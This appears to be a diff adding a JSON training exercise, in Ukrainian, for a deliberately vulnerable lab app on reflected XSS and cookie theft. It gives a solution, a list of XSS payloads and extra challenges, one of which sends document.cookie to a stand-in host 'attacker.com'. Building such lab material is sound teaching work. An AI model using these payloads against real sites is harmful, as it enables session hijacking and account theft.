@@ -1,0 +1,31 @@
+{
+  "id": "xss-reflected",
+  "title": "Відображена XSS: Викрадення Cookie",
+  "description": "Виявіть відображену XSS вразливість та створіть пейлоад для викрадення cookie",
+  "difficulty": "Початковий",
+  "category": "Cross-Site Scripting",
+  "task": "Додаток приймає параметр 'name' та відображає привітання. Знайдіть XSS вразливість та створіть скрипт, який відправить cookie на ваш сервер. Для тестування використовуйте alert().",
+  "goal": "Виконати JavaScript код, який відобразить вміст document.cookie",
+  "hint": "Спробуйте різні HTML теги: <script>, <img>, <svg>. Додаток може фільтрувати деякі теги, тому тестуйте різні варіанти. Використайте onerror або onload атрибути.",
+  "solution_approach": "<script>alert(document.cookie)</script> або <img src=x onerror=alert(document.cookie)>",
+  "validation": {
+    "type": "script_execution",
+    "check": "cookie_displayed"
+  },
+  "payloads_to_try": [
+    "<script>alert('XSS')</script>",
+    "<img src=x onerror=alert('XSS')>",
+    "<svg onload=alert('XSS')>",
+    "'-alert('XSS')-'",
+    "\"><script>alert('XSS')</script>"
+  ],
+  "filters": [
+    "Немає фільтрації (вразливий додаток)",
+    "Відображає input без екранування"
+  ],
+  "additional_challenges": [
+    "Спробуйте викрасти cookie: <script>fetch('http://attacker.com?c='+document.cookie)</script>",
+    "Спробуйте редирект: <script>window.location='http://attacker.com'</script>",
+    "Спробуйте модифікувати DOM: <script>document.body.innerHTML='Hacked!'</script>"
+  ]
+}
